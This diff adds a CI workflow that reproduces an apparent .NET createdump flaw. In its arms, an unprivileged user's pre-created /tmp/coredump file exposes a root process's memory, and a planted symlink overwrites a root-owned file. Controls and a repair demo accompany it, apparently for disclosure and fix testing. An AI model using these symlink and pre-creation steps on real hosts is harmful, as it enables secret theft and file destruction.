@@ -1,0 +1,238 @@
+name: H35-R10 createdump dump-write path (inert synthetic)
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  h35r10:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: Toolchain (served bits installed from public dot.net)
+        run: |
+          set -euxo pipefail
+          curl -fsSL https://dot.net/v1/dotnet-install.sh -o /tmp/dotnet-install.sh
+          bash /tmp/dotnet-install.sh --version 10.0.405 --install-dir "$HOME/dotnet-sdk"
+          bash /tmp/dotnet-install.sh --version 10.0.16 --runtime dotnet --install-dir "$HOME/dotnet-rt"
+          "$HOME/dotnet-sdk/dotnet" --list-sdks
+          "$HOME/dotnet-rt/dotnet" --list-runtimes
+          RT="$HOME/dotnet-rt/shared/Microsoft.NETCore.App/10.0.16"
+          echo "RUNTIME_DIR=$RT"
+          ls -l "$RT/createdump"
+          sha256sum "$RT/createdump" "$RT/libcoreclr.so"
+          file "$RT/createdump"
+          "$HOME/dotnet-rt/dotnet" --info
+
+      - name: Build inert crash app (synthetic canary in heap + env)
+        run: |
+          set -euxo pipefail
+          mkdir -p "$GITHUB_WORKSPACE/h35app"
+          cd "$GITHUB_WORKSPACE/h35app"
+          cat > app.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net10.0</TargetFramework>
+              <UseAppHost>false</UseAppHost>
+              <Nullable>disable</Nullable>
+              <ImplicitUsings>disable</ImplicitUsings>
+              <InvariantGlobalization>true</InvariantGlobalization>
+            </PropertyGroup>
+          </Project>
+          EOF
+          cat > Program.cs <<'EOF'
+          using System;
+          using System.IO;
+          using System.Threading;
+
+          internal static class P
+          {
+              private static readonly string[] HeapCanary = { "H35-CANARY-SYNTHETIC-20261213-R10", "h35-crash-app" };
+
+              private static void Main()
+              {
+                  string tag = Environment.GetEnvironmentVariable("H35_TAG") ?? "x";
+                  string secret = Environment.GetEnvironmentVariable("H35_ROOT_SECRET") ?? "SYNTHETIC-NO-SECRET";
+                  int pid = Environment.ProcessId;
+                  Console.WriteLine("PID=" + pid);
+                  File.WriteAllText("/tmp/h35-ready." + tag, secret.Length > 0 ? pid.ToString() : pid.ToString());
+                  string go = "/tmp/h35-go." + pid;
+                  for (int i = 0; i < 1200 && !File.Exists(go); i++)
+                  {
+                      Thread.Sleep(50);
+                  }
+                  Console.WriteLine("crashing; canary=" + HeapCanary[0] + " secret_len=" + secret.Length);
+                  Environment.FailFast("h35 synthetic fatal; canary=" + HeapCanary[0] + ";" + secret);
+              }
+          }
+          EOF
+          "$HOME/dotnet-sdk/dotnet" build -c Release -o out
+
+      - name: Arms A/B/C/D (pre-created dump path, root boundary, symlink, repair sim)
+        run: |
+          set -uo pipefail
+          ulimit -c 0
+          RTDOTNET="$HOME/dotnet-rt/dotnet"
+          RT="$HOME/dotnet-rt/shared/Microsoft.NETCore.App/10.0.16"
+          APP="$GITHUB_WORKSPACE/h35app/out/app.dll"
+          export DOTNET_ROOT="$HOME/dotnet-rt"
+          export DOTNET_MULTILEVEL_LOOKUP=0
+          export DOTNET_DbgEnableMiniDump=1
+          unset TMPDIR
+          FAIL=0
+          check() { if eval "$2"; then echo "ASSERT OK: $1"; else echo "ASSERT FAIL: $1"; FAIL=1; fi; }
+
+          wait_ready() {
+            local tag="$1" n=0
+            while [ ! -s "/tmp/h35-ready.$tag" ] && [ $n -lt 600 ]; do sleep 0.1; n=$((n+1)); done
+            [ -s "/tmp/h35-ready.$tag" ]
+          }
+
+          echo "===== ARM A: same-user, pre-created regular file at /tmp/coredump.<pid> ====="
+          export H35_TAG=a
+          "$RTDOTNET" "$APP" >/tmp/h35-a.log 2>&1 &
+          APID=$!
+          wait_ready a || { echo "APP A DID NOT START"; cat /tmp/h35-a.log; exit 1; }
+          PID=$(cat /tmp/h35-ready.a)
+          echo "victim_pid=$PID"
+          printf 'ATTACKER-PRECREATED-FILE-MARKER\n' > "/tmp/coredump.$PID"
+          chmod 0644 "/tmp/coredump.$PID"
+          ls -l "/tmp/coredump.$PID"
+          touch "/tmp/h35-go.$PID"
+          wait $APID; echo "app_exit=$?"
+          stat -c 'after_owner=%U after_group=%G after_mode=%a after_size=%s' "/tmp/coredump.$PID"
+          head -c 4 "/tmp/coredump.$PID" | od -An -tx1
+          echo "canary_hits=$(grep -a -c 'H35-CANARY-SYNTHETIC-20261213-R10' "/tmp/coredump.$PID" || true)"
+          sha256sum "/tmp/coredump.$PID"
+          check "A pre-created file keeps attacker mode (644) after rootless dump" "[ \"$(stat -c %a /tmp/coredump.$PID)\" = 644 ]"
+          check "A dump content contains synthetic canary" "grep -aq 'H35-CANARY-SYNTHETIC-20261213-R10' /tmp/coredump.$PID"
+          check "A dump is an ELF core (7f 45 4c 46)" "[ \"$(head -c 4 /tmp/coredump.$PID | od -An -tx1 | tr -d ' ')\" = 7f454c46 ]"
+
+          echo "===== ARM A2 (control): no pre-created file -> fresh dump is 0600 ====="
+          export H35_TAG=a2
+          "$RTDOTNET" "$APP" >/tmp/h35-a2.log 2>&1 &
+          APID=$!
+          wait_ready a2 || { echo "APP A2 DID NOT START"; cat /tmp/h35-a2.log; exit 1; }
+          PID2=$(cat /tmp/h35-ready.a2)
+          echo "victim_pid2=$PID2"
+          test -e "/tmp/coredump.$PID2" && echo "UNEXPECTED: path already exists"
+          touch "/tmp/h35-go.$PID2"
+          wait $APID; echo "app_exit=$?"
+          stat -c 'fresh_owner=%U fresh_mode=%a fresh_size=%s' "/tmp/coredump.$PID2"
+          check "A2 fresh dump created mode 0600" "[ \"$(stat -c %a /tmp/coredump.$PID2)\" = 600 ]"
+          check "A2 fresh dump owned by crash user" "[ \"$(stat -c %U /tmp/coredump.$PID2)\" = \"$(id -un)\" ]"
+
+          echo "===== ARM B: root crash + unprivileged pre-created file (root memory disclosure) ====="
+          SECRET="SYNTH-ROOT-SECRET-$(head -c 12 /dev/urandom | od -An -tx1 | tr -d ' \n')"
+          export H35_TAG=b
+          sudo env H35_TAG=b H35_ROOT_SECRET="$SECRET" DOTNET_DbgEnableMiniDump=1 DOTNET_ROOT="$HOME/dotnet-rt" DOTNET_MULTILEVEL_LOOKUP=0 "$RTDOTNET" "$APP" >/tmp/h35-b.log 2>&1 &
+          BPID=$!
+          wait_ready b || { echo "ROOT APP DID NOT START"; cat /tmp/h35-b.log; exit 1; }
+          RPID=$(cat /tmp/h35-ready.b)
+          echo "root_victim_pid=$RPID"
+          printf 'ATTACKER-PRECREATED-FILE-MARKER\n' > "/tmp/coredump.$RPID"
+          chmod 0644 "/tmp/coredump.$RPID"
+          ls -l "/tmp/coredump.$RPID"
+          touch "/tmp/h35-go.$RPID"
+          wait $BPID; echo "root_app_exit=$?"
+          sleep 1
+          stat -c 'root_dump_owner=%U root_dump_group=%G root_dump_mode=%a root_dump_size=%s' "/tmp/coredump.$RPID"
+          echo "root_secret_hits=$(grep -a -c "$SECRET" "/tmp/coredump.$RPID" || true)"
+          echo "canary_hits=$(grep -a -c 'H35-CANARY-SYNTHETIC-20261213-R10' "/tmp/coredump.$RPID" || true)"
+          sha256sum "/tmp/coredump.$RPID"
+          head -c 4 "/tmp/coredump.$RPID" | od -An -tx1
+          check "B root dump file remains owned by unprivileged attacker" "[ \"$(stat -c %U /tmp/coredump.$RPID)\" = \"$(id -un)\" ]"
+          check "B root dump file mode remains attacker-chosen 0644" "[ \"$(stat -c %a /tmp/coredump.$RPID)\" = 644 ]"
+          check "B unprivileged user can read root process memory (secret in dump)" "grep -aq \"$SECRET\" /tmp/coredump.$RPID"
+          check "B root dump contains synthetic canary" "grep -aq 'H35-CANARY-SYNTHETIC-20261213-R10' /tmp/coredump.$RPID"
+
+
+          echo "===== ARM B2 (negative control): root crash, no pre-created file -> root-owned 0600, unreadable by attacker ====="
+          export H35_TAG=b2
+          sudo env H35_TAG=b2 DOTNET_DbgEnableMiniDump=1 DOTNET_ROOT="$HOME/dotnet-rt" DOTNET_MULTILEVEL_LOOKUP=0 "$RTDOTNET" "$APP" >/tmp/h35-b2.log 2>&1 &
+          B2PID=$!
+          wait_ready b2 || { echo "ROOT APP B2 DID NOT START"; cat /tmp/h35-b2.log; exit 1; }
+          RPIDB2=$(cat /tmp/h35-ready.b2)
+          echo "root_control_pid=$RPIDB2"
+          test -e "/tmp/coredump.$RPIDB2" && echo "UNEXPECTED: control path already exists"
+          touch "/tmp/h35-go.$RPIDB2"
+          wait $B2PID; echo "root_control_exit=$?"
+          sleep 1
+          sudo stat -c 'root_control_owner=%U mode=%a size=%s' "/tmp/coredump.$RPIDB2"
+          if grep -aq 'H35-CANARY-SYNTHETIC-20261213-R10' "/tmp/coredump.$RPIDB2"; then echo "CONTROL-READ=YES"; else echo "CONTROL-READ=NO (permission denied expected)"; fi
+          check "B2 fresh root dump is root-owned 0600" "[ \"$(sudo stat -c %U:%a /tmp/coredump.$RPIDB2)\" = root:600 ]"
+          check "B2 unprivileged user cannot read the fresh root dump" "! grep -aq 'H35-CANARY-SYNTHETIC-20261213-R10' /tmp/coredump.$RPIDB2 2>/dev/null"
+
+          echo "===== ARM C: root crash + pre-created symlink -> arbitrary root-file overwrite ====="
+          export H35_TAG=c
+          sudo sh -c "printf 'ROOT-OWNED-VICTIM-FILE-MARKER\\n' > /root/h35-victim.c && chmod 600 /root/h35-victim.c"
+          sudo stat -c 'victim_before_owner=%U mode=%a size=%s' /root/h35-victim.c
+          sudo env H35_TAG=c H35_ROOT_SECRET="SYNTH-SYMLINK-SECRET-$RANDOM" DOTNET_DbgEnableMiniDump=1 DOTNET_ROOT="$HOME/dotnet-rt" DOTNET_MULTILEVEL_LOOKUP=0 "$RTDOTNET" "$APP" >/tmp/h35-c.log 2>&1 &
+          CPID=$!
+          wait_ready c || { echo "ROOT APP C DID NOT START"; cat /tmp/h35-c.log; exit 1; }
+          RPID2=$(cat /tmp/h35-ready.c)
+          echo "root_victim_pid2=$RPID2"
+          ln -s /root/h35-victim.c "/tmp/coredump.$RPID2"
+          ls -l "/tmp/coredump.$RPID2"
+          touch "/tmp/h35-go.$RPID2"
+          wait $CPID; echo "root_app_exit=$?"
+          sleep 1
+          sudo stat -c 'victim_after_owner=%U mode=%a size=%s' /root/h35-victim.c
+          sudo head -c 16 /root/h35-victim.c | od -An -tx1
+          echo "victim_original_marker_hits=$(sudo grep -a -c 'ROOT-OWNED-VICTIM-FILE-MARKER' /root/h35-victim.c || true)"
+          echo "victim_canary_hits=$(sudo grep -a -c 'H35-CANARY-SYNTHETIC-20261213-R10' /root/h35-victim.c || true)"
+          check "C root-owned victim file was overwritten through the symlink (ELF magic)" "[ \"$(sudo head -c 4 /root/h35-victim.c | od -An -tx1 | tr -d ' ')\" = 7f454c46 ]"
+          check "C original root victim content is gone" "! sudo grep -aq 'ROOT-OWNED-VICTIM-FILE-MARKER' /root/h35-victim.c"
+          check "C victim file still root-owned 0600 (write happened as root)" "[ \"$(sudo stat -c %U:%a /root/h35-victim.c)\" = root:600 ]"
+
+          echo "===== ARM D: repair simulation (owner-only contract) on the same paths ====="
+          cat > /tmp/fixed_open_dump.c <<'EOF'
+          #include <errno.h>
+          #include <fcntl.h>
+          #include <stdio.h>
+          #include <string.h>
+          #include <sys/stat.h>
+          #include <unistd.h>
+          int main(int argc, char **argv) {
+              if (argc < 2) return 2;
+              const char *p = argv[1];
+              struct stat st;
+              if (lstat(p, &st) == 0) {
+                  if (!S_ISREG(st.st_mode)) { fprintf(stderr, "REPAIR-REJECT non-regular (%s)\n", p); return 3; }
+                  if (unlink(p) != 0) { fprintf(stderr, "REPAIR-REJECT unlink %s\n", strerror(errno)); return 4; }
+              } else if (errno != ENOENT) { return 5; }
+              int fd = open(p, O_WRONLY | O_CREAT | O_EXCL, 0600);
+              if (fd < 0) { fprintf(stderr, "REPAIR-REJECT open %s\n", strerror(errno)); return 6; }
+              if (write(fd, "REPAIRED-OWNER-ONLY", 19) != 19) return 7;
+              close(fd);
+              printf("REPAIR-OK %s\n", p);
+              return 0;
+          }
+          EOF
+          gcc -O2 -Wall -o /tmp/fixed_open_dump /tmp/fixed_open_dump.c
+          printf 'ATTACKER-PRECREATED\n' > /tmp/h35-repair-target
+          chmod 0666 /tmp/h35-repair-target
+          /tmp/fixed_open_dump /tmp/h35-repair-target; echo "repair_regular_rc=$?"
+          stat -c 'repair_target_owner=%U mode=%a size=%s' /tmp/h35-repair-target
+          printf 'SYMLINK-TARGET-UNCHANGED\n' > /tmp/h35-sym-target
+          chmod 0600 /tmp/h35-sym-target
+          ln -sf /tmp/h35-sym-target /tmp/h35-repair-link
+          set +e
+          /tmp/fixed_open_dump /tmp/h35-repair-link
+          SYMRC=$?
+          set -e
+          echo "repair_symlink_rc=$SYMRC"
+          check "D repair replaces a pre-created regular file with 0600 owner-only content" "[ \"$(cat /tmp/h35-repair-target)\" = REPAIRED-OWNER-ONLY ] && [ \"$(stat -c %a /tmp/h35-repair-target)\" = 600 ]"
+          check "D repair refuses the symlink (rc=3) and leaves the target unchanged" "[ \"$SYMRC\" = 3 ] && [ \"$(cat /tmp/h35-sym-target)\" = SYMLINK-TARGET-UNCHANGED ] && [ -L /tmp/h35-repair-link ]"
+          /tmp/fixed_open_dump /tmp/h35-repair-fresh; echo "repair_fresh_rc=$?"
+          stat -c 'repair_fresh_owner=%U mode=%a' /tmp/h35-repair-fresh
+          check "D repair keeps the legitimate fresh path working (0600 owner-only)" "[ \"$(cat /tmp/h35-repair-fresh)\" = REPAIRED-OWNER-ONLY ] && [ \"$(stat -c %a /tmp/h35-repair-fresh)\" = 600 ]"
+
+          echo "===== EVIDENCE SUMMARY ====="
+          echo "runtime=$(grep -m1 '^ *Microsoft.NETCore.App 10.0.16' <("$RTDOTNET" --list-runtimes) || true)"
+          echo "createdump_sha256=$(sha256sum "$RT/createdump" | awk '{print $1}')"
+          echo "H35-R10-RESULT=$([ $FAIL -eq 0 ] && echo PASS || echo FAIL)"
+          exit $FAIL
